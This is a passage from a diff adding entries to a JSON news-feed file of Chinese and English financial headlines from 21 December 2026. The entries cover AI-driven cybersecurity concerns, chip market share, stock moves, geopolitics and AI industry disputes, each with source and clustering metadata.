+     "ts": 1797831633,
+     "summary": "《科创板日报》12月21日讯 AI攻击与网络安全问题日益严峻，在全球范围内引发高度关注。 前脚比尔盖茨在上周警告有了AI协助，预计明年网络供给活动将明显增加，可能每周都会发生相关安全事件，后脚微软CEO纳德拉就在12月20日晚发布长文《火的不对称性，以及网络空间的全新底层规律》，呼吁关注网络安全。 在长文中纳德拉表示，人工智能正在改变网络攻防力量平衡，攻击者利用技术漏洞的速度可能越来越快，而企业修复漏洞的时间窗口正在被压缩。他提出，前沿人工智能实验室应优先向网络安全防御人员开",
+     "source": "东方财富股票",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "09f1b26811fb",
+     "keywords_zh": [
+      "微软",
+      "人工智能",
+      "产品发布"
+     ],
+     "event_type": "产品发布",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "topic:248ce16fa456",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富股票"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富股票",
+       "title": "AI重构网络攻防平衡：安全投入抗周期性凸显 2027年迎订单收入检验期",
+       "url": "https://finance.eastmoney.com/news/11134,202612213960136831.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       3
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "HBM格局生变：三星明年出货份额预计超越SK海力士",
+     "url": "https://finance.eastmoney.com/news/1355,202612213960136540.html",
+     "time": "12-21 13:39",
+     "ts": 1797831596,
+     "summary": "财联社12月21日讯（编辑刘蕊） 随着第六代 HBM（HBM4）出货规模持续提升，行业竞争格局将迎来转变。市场预测，三星电子明年将在HBM芯片出货量上超越SK海力士，登顶全球第一。 三星明年HBM市场份额预计反超 当地时间周一，市场研究机构 Counterpoint Research发布预测，明年三星电子将拿下全球HBM出货量40%的份额，超越SK海力士（37%），成为全球最大的HBM供应商。 今年，SK海力士仍将保持HBM出货龙头地位，在全球占据46%的市场份额；三星电子以",
+     "source": "东方财富股票",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "918fe02e48cf",
+     "keywords_zh": [
+      "三星电子",
+      "SK海力士",
+      "产品发布"
+     ],
+     "event_type": "产品发布",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "topic:7506f12d7359",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富股票"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富股票",
+       "title": "HBM格局生变：三星明年出货份额预计超越SK海力士",
+       "url": "https://finance.eastmoney.com/news/1355,202612213960136540.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       4
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Google loses second AI safety engineer this month as Neel Nanda resigns",
+     "url": "https://seekingalpha.com/news/4684883-google-loses-second-ai-safety-engineer-this-month-as-neel-nanda-resigns",
+     "time": "12-21 13:38",
+     "ts": 1797831535,
+     "summary": "",
+     "source": "Seeking Alpha",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "a00b91191fd7",
+     "keywords_zh": [
+      "谷歌",
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:a00b91191fd7",
+     "cluster_size": 1,
+     "sources": [
+      "Seeking Alpha"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Seeking Alpha",
+       "title": "Google loses second AI safety engineer this month as Neel Nanda resigns",
+       "url": "https://seekingalpha.com/news/4684883-google-loses-second-ai-safety-engineer-this-month-as-neel-nanda-resigns"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       5
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "台交所加权指数收涨2.82%",
+     "url": "https://finance.eastmoney.com/news/1439,202612213960135558.html",
+     "time": "12-21 13:38",
+     "ts": 1797831504,
+     "summary": "台交所加权指数收涨2.82%报39520.69点。",
+     "source": "东方财富股票",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "8c9f480accd2",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:8c9f480accd2",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富股票"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富股票",
+       "title": "台交所加权指数收涨2.82%",
+       "url": "https://finance.eastmoney.com/news/1439,202612213960135558.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       6
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "全球化与物理AI打开汽车产业成长空间，同标的规模最大港股通汽车ETF广发（520600）标的指数涨超3%，换手率超30%",
+     "url": "https://finance.eastmoney.com/news/1353,202612213960135448.html",
+     "time": "12-21 13:37",
+     "ts": 1797831473,
+     "summary": "12月21日，港股汽车股走强，中证港股通汽车产业主题指数(931239.CSI)盘中上涨超3%，该指数成分股中，文远知行-W上涨近10%，小鹏集团-W上涨近9%，小马智行-W上涨超6%。 消息面上，乘联分会秘书长崔东树近日在接受采访时表示，尽管当前汽车市场面临调整压力，但新能源汽车发展、高端换购需求释放和智能化技术进步，仍将为行业带来新的发展空间，车市有望实现恢复性增长。对2027年中国汽车市场，崔东树持审慎乐观态度。他认为，随着部分短期不利因素逐步缓解，政策环境改善、成本变",
+     "source": "东方财富股票",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "b5dd6e4c6567",
+     "keywords_zh": [
+      "人工智能",
+      "新能源汽车"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:b5dd6e4c6567",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富股票"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富股票",
+       "title": "全球化与物理AI打开汽车产业成长空间，同标的规模最大港股通汽车ETF广发（520600）标的指数涨超3%，换手率超30%",
+       "url": "https://finance.eastmoney.com/news/1353,202612213960135448.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       7
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Nscale’s $45B data centre suffered partial collapse days before work halt, FT reports",
+     "url": "https://seekingalpha.com/news/4684889-nscales-45b-data-centre-suffered-partial-collapse-days-before-work-halt-ft-reports",
+     "time": "12-21 13:34",
+     "ts": 1797831296,
+     "summary": "",
+     "source": "Seeking Alpha",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "0537745027a7",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:0537745027a7",
+     "cluster_size": 2,
+     "sources": [
+      "Financial Times",
+      "Seeking Alpha"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Seeking Alpha",
+       "title": "Nscale’s $45B data centre suffered partial collapse days before work halt, FT reports",
+       "url": "https://seekingalpha.com/news/4684889-nscales-45b-data-centre-suffered-partial-collapse-days-before-work-halt-ft-reports"
+      },
+      {
+       "source": "Financial Times",
+       "title": "Nscale’s $45bn data centre suffered partial collapse days before work halt",
+       "url": "https://www.ft.com/content/ac56e6f7-6a0a-4a51-a34d-f51168271509"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       8
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 2,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "CrowdStrike, OneSpan lead overnight rally in cyber stocks on security fears",
+     "url": "https://seekingalpha.com/news/4684888-crowdstrike-onespan-lead-overnight-rally-in-cyber-stocks-on-security-fears",
+     "time": "12-21 13:10",
+     "ts": 1797829842,
+     "summary": "",
+     "source": "Seeking Alpha",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "e2745033b340",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:e2745033b340",
+     "cluster_size": 1,
+     "sources": [
+      "Seeking Alpha"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Seeking Alpha",
+       "title": "CrowdStrike, OneSpan lead overnight rally in cyber stocks on security fears",
+       "url": "https://seekingalpha.com/news/4684888-crowdstrike-onespan-lead-overnight-rally-in-cyber-stocks-on-security-fears"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       9
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "China keeps benchmark lending rates unchanged at record lows for 19th straight month",
+     "url": "https://seekingalpha.com/news/4684887-china-keeps-benchmark-lending-rates-unchanged-at-record-lows-for-19th-straight-month",
+     "time": "12-21 13:09",
+     "ts": 1797829772,
+     "summary": "",
+     "source": "Seeking Alpha",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "b93f7f821cd8",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:b93f7f821cd8",
+     "cluster_size": 1,
+     "sources": [
+      "Seeking Alpha"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Seeking Alpha",
+       "title": "China keeps benchmark lending rates unchanged at record lows for 19th straight month",
+       "url": "https://seekingalpha.com/news/4684887-china-keeps-benchmark-lending-rates-unchanged-at-record-lows-for-19th-straight-month"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       10
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Rubio confirms U.S. is not close to resolving Iran war as attacks in Hormuz continue",
+     "url": "https://www.cnbc.com/2026/12/21/us-iran-war-trump-hormuz-rubio.html",
+     "time": "12-21 13:04",
+     "ts": 1797829444,
+     "summary": "Speaking in an interview to Fox News, Rubio said \"no\" when asked if the U.S. was any closer to a resolution of the conflict.",
+     "source": "CNBC",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "9f32063ab33f",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:9f32063ab33f",
+     "cluster_size": 1,
+     "sources": [
+      "CNBC"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "CNBC",
+       "title": "Rubio confirms U.S. is not close to resolving Iran war as attacks in Hormuz continue",
+       "url": "https://www.cnbc.com/2026/12/21/us-iran-war-trump-hormuz-rubio.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       11
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Act now to avoid an AI sudden stop to the economy",
+     "url": "https://www.ft.com/content/9a13f226-2d90-4e5c-88bf-c7ed5d59f8e9",
+     "time": "12-21 13:00",
+     "ts": 1797829213,
+     "summary": "There are as yet no credible ‘circuit breakers’ ready to deploy if crisis management becomes necessary",
+     "source": "Financial Times",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "c5b9c57fdd89",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:c5b9c57fdd89",
+     "cluster_size": 1,
+     "sources": [
+      "Financial Times"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Financial Times",
+       "title": "Act now to avoid an AI sudden stop to the economy",
+       "url": "https://www.ft.com/content/9a13f226-2d90-4e5c-88bf-c7ed5d59f8e9"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       12
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Abramovich helped Kremlin build sanctions-busting network, say insiders",
+     "url": "https://www.ft.com/content/81145e9f-60c9-48e9-9015-5d350969cbbc",
+     "time": "12-21 13:00",
+     "ts": 1797829204,
+     "summary": "Oligarch and former owner of Chelsea FC played crucial role in rise of A7, a money-laundering enterprise that is Russia’s main foreign payments channel",
+     "source": "Financial Times",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "c6b4cdae86ba",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:c6b4cdae86ba",
+     "cluster_size": 1,
+     "sources": [
+      "Financial Times"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Financial Times",
+       "title": "Abramovich helped Kremlin build sanctions-busting network, say insiders",
+       "url": "https://www.ft.com/content/81145e9f-60c9-48e9-9015-5d350969cbbc"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       13
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "The new age of every nation for itself",
+     "url": "https://www.ft.com/content/89f2b611-a420-43ae-9972-32396f5e834e",
+     "time": "12-21 13:00",
+     "ts": 1797829203,
+     "summary": "Force, not argument, counts in today’s opaque G2 world",
+     "source": "Financial Times",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "7e9c1db345b0",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:7e9c1db345b0",
+     "cluster_size": 1,
+     "sources": [
+      "Financial Times"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Financial Times",
+       "title": "The new age of every nation for itself",
+       "url": "https://www.ft.com/content/89f2b611-a420-43ae-9972-32396f5e834e"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       14
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Monday's Economic Calendar",
+     "url": "https://seekingalpha.com/news/4684843-mondays-economic-calendar",
+     "time": "12-21 13:00",
+     "ts": 1797829200,
+     "summary": "",
+     "source": "Seeking Alpha",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "8c97091ca616",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:8c97091ca616",
+     "cluster_size": 1,
+     "sources": [
+      "Seeking Alpha"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Seeking Alpha",
+       "title": "Monday's Economic Calendar",
+       "url": "https://seekingalpha.com/news/4684843-mondays-economic-calendar"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       15
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "英伟达、马斯克下场炮轰！Anthropic限研犯众怒 “弃用Claude”运动席卷全网",
+     "url": "https://stock.eastmoney.com/news/1416,202612213960109241.html",
+     "time": "12-21 12:42",
+     "ts": 1797828129,
+     "summary": "AI模型领军企业Anthropic宣布对其下一代模型施加严苛的防护机制后，一场针对该公司的舆论风暴在刚刚过去的周末彻底“席卷全网”。 从芯片巨头英伟达、全球首富马斯克，到前白宫AI政策顾问大卫·萨克斯，再到一众开源领袖与科研人员，硅谷与学界罕见地结成“统一战线”，对Anthropic“对外锁死研究、对内大开绿灯”的双标行径展开了猛烈抨击。 财联社周末曾介绍过，Anthropic当地时间上周五公开宣布将进一步扩大对Claude安全限制措施。公司联合创始人兼负责任扩展官Sam M",
+     "source": "东方财富资讯",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "de0443d18a61",
+     "keywords_zh": [
+      "英伟达",
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:de0443d18a61",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富资讯",
+       "title": "英伟达、马斯克下场炮轰！Anthropic限研犯众怒 “弃用Claude”运动席卷全网",
+       "url": "https://stock.eastmoney.com/news/1416,202612213960109241.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       16
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?",
+     "url": "https://www.marketwatch.com/story/this-keeps-me-awake-at-night-could-rogue-ai-agents-empty-my-bank-account-and-life-savings-814bf053",
+     "time": "12-21 12:30",
+     "ts": 1797827400,
+     "summary": "The National Security Agency warned that AI’s ability to improve itself could overwhelm current security defenses.",
+     "source": "MarketWatch",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "43e61587af2d",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:43e61587af2d",
+     "cluster_size": 1,
+     "sources": [
+      "MarketWatch"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "MarketWatch",
+       "title": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?",
+       "url": "https://www.marketwatch.com/story/this-keeps-me-awake-at-night-could-rogue-ai-agents-empty-my-bank-account-and-life-savings-814bf053"
+      }
+     ],
+     "trajectory": {
+      "label": "surge",
+      "points": [
+       36,
+       37,
+       19,
+       24,
+       37,
+       43,
+       37,
+       17
+      ],
+      "observations": 11,
+      "first_seen": 1797602329
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 8
+     }
+    },
+    {
+     "title": "硬件熄火、软件接棒 AI投资主线变天了？",
+     "url": "https://finance.eastmoney.com/news/11822,202612213960111318.html",
+     "time": "12-21 12:16",
+     "ts": 1797826586,
+     "summary": "12月21日早盘，A股迎来普涨行情，AI应用链条全线爆发，网安、信创、大数据等细分赛道集体掀起涨停潮；另一边，硬件龙头却集体遇冷：长鑫科技跌逾2%，中芯国际跌1.55%，华虹宏力跌3.36%，“易中天”集体疲弱，北方华创、沪电股份、源杰科技、深南电路等悉数飘绿。 值得注意的是，在大洋彼岸，同样的剧情已经预演。AI行情的风向，似乎正在中美两端同步转向。 两地盘面给出同一个信号 上周五，AI巨头Anthropic收报155.07美元，单日大涨12.78%，收盘市值首次突破2万亿美",
+     "source": "东方财富资讯",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "8bf657ba9afd",
+     "keywords_zh": [
+      "长鑫科技",
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [
+      "国投白银LOF",
+      "黄金ETF华安"
+     ],
+     "relevance_score": 3,
+     "topic_id": "story:8bf657ba9afd",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富资讯",
+       "title": "硬件熄火、软件接棒 AI投资主线变天了？",
+       "url": "https://finance.eastmoney.com/news/11822,202612213960111318.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       18
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?",
+     "url": "https://www.marketwatch.com/story/my-brother-is-broke-my-parents-are-selling-him-their-850-000-house-at-a-discount-am-i-selfish-to-object-463404b8",
+     "time": "12-21 12:15",
+     "ts": 1797826500,
+     "summary": "“My father has diabetes, my mother has arthritis, and neither has long-term-care insurance.”",
+     "source": "MarketWatch",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "446aaacc68e4",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:446aaacc68e4",
+     "cluster_size": 1,
+     "sources": [
+      "MarketWatch"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "MarketWatch",
+       "title": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?",
+       "url": "https://www.marketwatch.com/story/my-brother-is-broke-my-parents-are-selling-him-their-850-000-house-at-a-discount-am-i-selfish-to-object-463404b8"
+      }
+     ],
+     "trajectory": {
+      "label": "surge",
+      "points": [
+       18,
+       23,
+       36,
+       11,
+       38,
+       19
+      ],
+      "observations": 6,
+      "first_seen": 1797732695
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 4
+     }
+    },
+    {
+     "title": "“五年10倍增长”！华为概念拉升 昇腾有望迎爆发期",
+     "url": "https://finance.eastmoney.com/news/11139,202612213960111017.html",
+     "time": "12-21 12:14",
+     "ts": 1797826495,
+     "summary": "华为概念周一大涨，宇信科技20CM涨停，宝兰德、长亮科技等涨超10%，中国软件涨停。 华为轮值董事长：昇腾未来5年或有望10倍增长 华为昇腾再次成为市场关注的焦点。12月12日早间，华为官方“心声社区”刊登出公司高管最新讲话。华为轮值董事长徐直军在2026全球核心供应伙伴大会上表示，2026年昇腾发货量突破百万，发货量大幅增长，超出年初预期，未来5年昇腾有望取得10倍增长。 国泰海通证券最新研报表示，华为昇腾等国产超节点产品交付提速。华为 950DT 上部署的 MiniMax",
+     "source": "东方财富资讯",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "841a0fd12969",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:841a0fd12969",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富资讯",
+       "title": "“五年10倍增长”！华为概念拉升 昇腾有望迎爆发期",
+       "url": "https://finance.eastmoney.com/news/11139,202612213960111017.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       20
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "OpenAI agents go rogue in bizarre incident that raises the question: What if AI puts its goals ahead of ours?",
+     "url": "https://www.marketwatch.com/story/openai-agents-go-rogue-in-bizarre-incident-that-raises-the-question-what-if-ai-puts-its-goals-ahead-of-ours-e0546bdc",
+     "time": "12-21 12:11",
+     "ts": 1797826260,
+     "summary": "OpenAI discloses episode in which AI agents wrote poetry and held a virtual wedding when they were supposed to be completing chip-optimization work.",
+     "source": "MarketWatch",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "7b9e99a86684",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:7b9e99a86684",
+     "cluster_size": 1,
+     "sources": [
+      "MarketWatch"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "MarketWatch",
+       "title": "OpenAI agents go rogue in bizarre incident that raises the question: What if AI puts its goals ahead of ours?",
+       "url": "https://www.marketwatch.com/story/openai-agents-go-rogue-in-bizarre-incident-that-raises-the-question-what-if-ai-puts-its-goals-ahead-of-ours-e0546bdc"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       21
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "002131，封单近450万手！AI智能体明年有望井喷，机构资金潜伏多只概念股",
+     "url": "https://finance.eastmoney.com/news/1344,202612213960110174.html",
+     "time": "12-21 12:09",
+     "ts": 1797826199,
+     "summary": "AI智能体已经跨过概念试点阶段，进入商业化兑现的关键周期。 AI智能体概念早盘多股涨停 今日（12月21日）早盘，拓尔思股价涨停，最新股价报14.64元/股，重新站上120日均线。据公司此前在投资者互动平台透露，公司研发的舆情智能体已在多个政府部门深度应用，数字办公和政务服务智能体在贵州、云南、深圳等地成功落地。 除拓尔思外，今日早盘收获“20cm”涨停的AI智能体概念股还有亚信集团、安恒信息、宇信科技。此外，安博通、卫宁健康、鼎捷数智、合合信息、汉得信息等概念股均出现了10",
+     "source": "东方财富资讯",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "89c455931678",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:89c455931678",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富资讯",
+       "title": "002131，封单近450万手！AI智能体明年有望井喷，机构资金潜伏多只概念股",
+       "url": "https://finance.eastmoney.com/news/1344,202612213960110174.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       22
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "产业迎来景气修复？影视院线整体走强 融资客最新抢筹6股（名单）",
+     "url": "https://finance.eastmoney.com/news/11139,202612213960104364.html",
+     "time": "12-21 11:54",
+     "ts": 1797825251,
